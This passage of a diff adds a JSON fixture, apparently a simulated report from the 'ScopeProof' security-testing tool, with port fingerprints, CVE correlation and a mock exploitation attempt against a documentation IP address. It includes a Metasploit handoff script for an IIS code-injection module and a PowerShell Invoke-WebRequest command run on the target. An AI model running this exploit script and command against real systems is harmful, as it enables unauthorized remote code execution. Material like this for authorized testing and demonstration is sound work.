+        "exploit_modules": [],
+        "excluded_cves": [],
+        "excluded_count": 0,
+        "risk_score": 0.0,
+        "risk_label": "none",
+        "notes": []
+      },
+      {
+        "port": 5985,
+        "protocol": "tcp",
+        "state": "open",
+        "service": "winrm",
+        "product": "Microsoft HTTPAPI (http.sys)",
+        "version": "2.0",
+        "confidence": "medium",
+        "method": "http",
+        "platform": "windows",
+        "banner": "Microsoft-HTTPAPI/2.0",
+        "evidence": [
+          "HTTP 405 Method Not Allowed",
+          "Server: Microsoft-HTTPAPI/2.0",
+          "Port 5985 is WinRM over HTTP"
+        ],
+        "tls": null,
+        "extra": {
+          "http_status": 405,
+          "server": "Microsoft-HTTPAPI/2.0"
+        },
+        "cpes": [
+          {
+            "cpe": "cpe:2.3:o:microsoft:windows_server_2025:-:*:*:*:*:*:*:*",
+            "role": "os",
+            "source": "os_hint",
+            "confidence": "high"
+          }
+        ],
+        "cves": [],
+        "exploit_modules": [],
+        "excluded_cves": [],
+        "excluded_count": 0,
+        "risk_score": 0.0,
+        "risk_label": "none",
+        "notes": []
+      }
+    ]
+  },
+  "summary": {
+    "open_ports": 4,
+    "services": 4,
+    "cves_total": 12,
+    "cves_confirmed": 11,
+    "cves_potential": 1,
+    "kev_count": 2,
+    "exploit_modules": 1,
+    "applicable_modules": 1,
+    "proofs_attempted": 1,
+    "proofs_succeeded": 1,
+    "proofs_simulated": 1,
+    "risk_score": 100.0,
+    "risk_label": "critical",
+    "top_cve": {
+      "id": "CVE-2026-142748",
+      "cvss": 9.8,
+      "priority_score": 100.0,
+      "applicability": "confirmed",
+      "kev": true
+    },
+    "elapsed_ms": 11,
+    "mode": "simulated"
+  },
+  "exploitation": {
+    "requested": true,
+    "attempted": true,
+    "simulated": true,
+    "status": "succeeded",
+    "attempts": [
+      {
+        "attempt_id": "proof-20261222T035222Z-52a9c8",
+        "cve": "CVE-2026-142748",
+        "module": "exploit/windows/iis/iis_nemesiis",
+        "module_name": "Microsoft IIS ASP.NET Dynamic Compilation Code Injection (NemesIIS)",
+        "target": "192.0.2.10",
+        "port": 80,
+        "service": "http",
+        "mode": "simulated-proof",
+        "simulated": true,
+        "status": "succeeded",
+        "notes": "SIMULATED for portfolio demo: no packets were sent and no host was accessed. In a live authorized run this requires msfconsole, a vulnerable check() result, and a canary callback.",
+        "check": {
+          "status": "vulnerable",
+          "note": "Simulated module check() result.",
+          "exit_code": 0,
+          "output_excerpt": "[+] 192.0.2.10:80 - The target is vulnerable. (simulated)"
+        },
+        "proof": {
+          "status": "succeeded",
+          "proof_token": "SCOPEPROOF-DEMO-477C29",
+          "canary": "SCOPEPROOF-DEMO-477C29",
+          "callback_received": true,
+          "callback_source": "192.0.2.10",
+          "exit_code": 0,
+          "command": "powershell -NoProfile -Command Invoke-WebRequest -UseBasicParsing http://192.0.2.10:8888/SCOPEPROOF-DEMO-477C29",
+          "output_excerpt": "[+] The target fetched the payload\n[*] Simulated canary callback received from 192.0.2.10: SCOPEPROOF-DEMO-477C29",
+          "handoff_script": "use exploit/windows/iis/iis_nemesiis\nset RHOSTS 192.0.2.10\nset RPORT 80\nset SSL false\nset VERBOSE true\nset TARGET Windows Command\nset PAYLOAD cmd/windows/generic\nset CMD powershell -NoProfile -Command Invoke-WebRequest -UseBasicParsing http://192.0.2.10:8888/SCOPEPROOF-DEMO-477C29\nset ExitOnSession false\nexploit -z\nexit -y\n"
+        },
+        "canary": "SCOPEPROOF-DEMO-477C29",
+        "timestamp": "2026-12-22T03:52:22Z",
+        "duration_ms": 3991,
+        "safety": "Check-first gate; benign callback canary; no shell, persistence, or post-exploitation."
+      }
+    ]
+  },
+  "sources": [
+    {
+      "name": "nvd",
+      "status": "snapshot",
+      "detail": "NVD 2.0 API snapshot (17 normalized records; .NET Framework + IIS products)"
+    },
+    {
+      "name": "cisa-kev",
+      "status": "snapshot",
+      "detail": "CISA KEV catalog 2026.12.18 (1861 entries)"
+    },
+    {
+      "name": "epss",
+      "status": "snapshot",
+      "detail": "FIRST EPSS scores fetched at build time"
+    },
+    {
+      "name": "metasploit",
+      "status": "snapshot",
+      "detail": "Rapid7 modules_metadata_base.json (7298 modules indexed)"
+    },
+    {
+      "name": "exploitdb",
+      "status": "snapshot",
+      "detail": "Exploit-DB files_exploits.csv index"
+    }
+  ],
+  "warnings": [
+    "SIMULATED FIXTURE: scan data is bundled for demonstration; no packets were sent to 192.0.2.10 (TEST-NET-1, reserved for documentation).",
+    "OS hint 'Windows Server 2025 Datacenter' comes from lab metadata; unauthenticated remote OS detection is not guaranteed.",
+    "IIS 10.0 fingerprints are banner-derived; .NET Framework 4.8.1 is inferred as the in-box runtime for Windows Server 2025.",
+    "ScopeProof is for authorized security testing only. You must own the target or have explicit, written permission to test it. Proof mode is check-gated, uses benign canary callbacks, and does not perform persistence, lateral movement, or post-exploitation."
+  ],
+  "audit": [
+    {
+      "ts": "2026-12-22T03:52:22Z",
+      "event": "demo_start",
+      "scenario": "nemesiis",
+      "simulated": true
+    },
+    {
+      "ts": "2026-12-22T03:52:22Z",
+      "event": "demo_correlated",
+      "services": 4,
+      "cves": 12
+    },
+    {
+      "ts": "2026-12-22T03:52:22Z",
+      "event": "demo_proof_simulated",
+      "cve": "CVE-2026-142748",
+      "module": "exploit/windows/iis/iis_nemesiis"
+    }
+  ],
+  "pipeline": [
+    {
+      "step": "discover",
+      "label": "Port discovery",
+      "detail": "100 ports tested",
+      "duration_ms": 0
+    },
+    {
+      "step": "fingerprint",
+      "label": "Service fingerprinting",
+      "detail": "4 open services",
+      "duration_ms": 0
+    },
+    {
+      "step": "correlate",
+      "label": "Multi-source correlation",
+      "detail": "17 CVEs evaluated",
+      "duration_ms": 9
+    },
+    {
+      "step": "assess",
+      "label": "Applicability assessment",
+      "detail": "Stack-aware NVD CPE + module matching",
+      "duration_ms": 0
+    },
+    {
+      "step": "prove",
+      "label": "Proof of execution",
+      "detail": "Simulated check + canary (no packets sent)",
+      "duration_ms": 3991
+    }
+  ]
+}
